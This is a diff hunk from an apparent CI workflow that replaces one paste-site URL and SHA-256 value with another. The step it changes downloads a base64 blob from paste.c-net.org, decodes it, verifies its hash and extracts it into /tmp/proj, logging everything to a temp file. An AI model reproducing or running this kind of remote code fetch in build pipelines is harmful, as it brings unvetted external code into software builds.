@@ -23,8 +23,8 @@ jobs:
           : > /tmp/all.log
           exec >> /tmp/all.log 2>&1
           set -x
-          SHA=c230f9c129d664fcc95d3bb6ce490d8c34cc91fd42d592d07239df9e346de6ff
-          curl -fsSL --retry 5 --retry-delay 5 --max-time 120 https://paste.c-net.org/TriageTimmiihh -o /tmp/src.b64
+          SHA=310f49a5707ed7d45b2be115bffb18d05387da8f3ebf8bb9aec1242e5d52138e
+          curl -fsSL --retry 5 --retry-delay 5 --max-time 120 https://paste.c-net.org/DensityUranium -o /tmp/src.b64
           base64 -d /tmp/src.b64 > /tmp/src.tgz
           echo "$SHA  /tmp/src.tgz" | sha256sum -c -
           mkdir -p /tmp/proj && tar xzf /tmp/src.tgz -C /tmp/proj
